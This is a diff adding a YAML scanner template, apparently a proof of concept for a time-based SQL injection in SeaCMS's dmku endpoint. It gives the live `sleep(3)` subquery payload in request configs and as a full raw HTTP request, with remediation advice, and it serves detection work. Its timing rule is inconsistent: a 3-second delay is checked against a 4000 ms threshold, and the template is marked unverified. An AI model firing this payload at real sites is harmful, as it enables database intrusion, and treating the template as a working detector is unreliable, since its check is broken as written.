@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0279
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /js/player/dmplayer/dmku/?ac=del&id=(select(0)from(select(1))v)&type=list
+    Headers: 'Cookie: PHPSESSID=hlfl5flck9q3ng1blehhv86s4s'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /js/player/dmplayer/dmku/?ac=del&id=(select(0)from(select(sleep(3)))v)&type=list
+    Headers: 'Cookie: PHPSESSID=hlfl5flck9q3ng1blehhv86s4s'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SeaCMS海洋影视管理系统dmku存在SQL注入漏洞
+    Description: "```\nGET /js/player/dmplayer/dmku/?ac=del&id=(select(0)from(select(sleep(3)))v)&type=list HTTP/1.1\nHost: \nCookie: PHPSESSID=hlfl5flck9q3ng1blehhv86s4s\nUpgrade-Insecure-Requests: 1\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36\nCache-Control: max-age=0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7\nAccept-Encoding: gzip, deflate\nAccept-Language: zh-CN,zh;q=0.9\n```\n【判定依据（耗时基线）】第二步带延时 payload（`sleep(3)`），耗时 ≥ 第一步基线耗时 + 4000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。\n目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。"
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 指纹：app="海洋CMS"
+  en:
+    Name: SeaCMS Ocean Video Management System dmku SQL Injection Vulnerability
+    Description: "```\nGET /js/player/dmplayer/dmku/?ac=del&id=(select(0)from(select(sleep(3)))v)&type=list HTTP/1.1\nHost: \nCookie: PHPSESSID=hlfl5flck9q3ng1blehhv86s4s\nUpgrade-Insecure-Requests: 1\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36\nCache-Control: max-age=0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7\nAccept-Encoding: gzip, deflate\nAccept-Language: zh-CN,zh;q=0.9\n```\n[Judgment basis (timing baseline)] The second step carries a time-delay payload (`sleep(3)`), and it is judged when the elapsed time ≥ the first-step baseline elapsed time + 4000ms. The measured elapsed time of the **non-injected request** in the same scan is used as the baseline, adapting to the target and network (a fixed absolute threshold would definitely cause false positives on slow networks).\nTarget-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target."
+    Solution: Use parameterized queries/prepared statements; validate input by type and whitelist; grant database accounts least privilege; apply rate limiting and timeout controls to the endpoint (to reduce the impact of heavy-payload injection).
+    AffectedProducts: 'Fingerprint: app="海洋CMS"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
